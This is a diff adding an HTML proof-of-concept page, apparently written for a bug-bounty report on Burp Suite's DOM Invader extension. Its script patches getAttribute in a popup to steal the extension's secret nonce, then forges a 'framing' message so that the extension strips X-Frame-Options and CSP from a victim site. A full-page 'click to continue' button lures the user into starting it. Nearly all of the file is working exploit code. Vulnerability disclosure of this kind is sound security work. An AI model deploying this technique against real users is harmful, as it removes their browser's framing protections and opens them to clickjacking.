@@ -1,0 +1,62 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>DOM Invader PoC</title>
+<body style="margin:0;font-family:system-ui,sans-serif">
+<button id="go" style="width:100vw;height:100vh;font-size:32px;border:0;background:#f4f4f8;cursor:pointer">
+  Click anywhere to continue
+</button>
+<script>
+// PoC for HackerOne / PortSwigger. Open this page in Burp's embedded browser (default settings).
+// VICTIM is any page that forbids framing; portswigger.net sends X-Frame-Options: SAMEORIGIN and a strict CSP.
+const VICTIM = new URLSearchParams(location.search).get('victim') || 'https://portswigger.net/';
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+document.getElementById('go').onclick = async () => {
+  // 1. Same-origin popup. Chromium reuses the popup's initial about:blank Window for popup.html,
+  //    so anything patched on it now is still there when DOM Invader's page script starts.
+  const w = window.open('popup.html');
+  let nonce = null, enabled = null;
+  const proto = w.Element.prototype, realGetAttribute = proto.getAttribute;
+  proto.getAttribute = function (name) {
+    const value = realGetAttribute.apply(this, arguments);
+    // 2. DOM Invader's page script saves this patched function as its "pristine" getAttribute
+    //    and uses it to read its settings, which include the per-document secret nonce.
+    if (name === 'data-dom-invader-settings' && value) {
+      try { const s = JSON.parse(value); nonce = s.nonce; enabled = s.settings && s.settings.enabled; } catch (e) {}
+    }
+    if (name === 'data-dom-invader-pending' && value) nonce = value;
+    return value;
+  };
+  for (let i = 0; i < 200 && !nonce; i++) await sleep(50);
+  for (let i = 0; i < 100 && !(w.document && w.document.getElementById('log')); i++) await sleep(50);
+
+  const d = w.document;
+  const log = t => { const p = d.createElement('div'); p.textContent = t; d.getElementById('log').appendChild(p); };
+  const frame = slot => { const f = d.createElement('iframe'); f.src = VICTIM; d.getElementById(slot).appendChild(f); };
+
+  log('Victim page: ' + VICTIM);
+  log('DOM Invader enabled: ' + enabled);
+  log('Stolen DOM Invader nonce: ' + nonce);
+  if (!nonce) { log('No nonce captured - is this Burp\'s embedded browser?'); return; }
+
+  // 3. Control: the victim refuses to be framed.
+  frame('before');
+  await sleep(4000);
+
+  // 4. Speak DOM Invader's private page-to-extension protocol using the stolen nonce.
+  const reply = new Promise(res => {
+    d.addEventListener('dom-invader-bridge-' + nonce, e => res(String(e.detail)), { once: true });
+    setTimeout(() => res('(no reply)'), 5000);
+  });
+  d.dispatchEvent(new w.CustomEvent('dom-invader-page-' + nonce, {
+    detail: JSON.stringify({ type: 'framing', id: 1, frames: 1000 })
+  }));
+  log('Extension reply to "framing": ' + await reply);
+  await sleep(500);
+
+  // 5. Same victim URL again: X-Frame-Options and Content-Security-Policy are now stripped.
+  frame('after');
+  log('Done. Left frame = before, right frame = after.');
+};
+</script>
+</body>
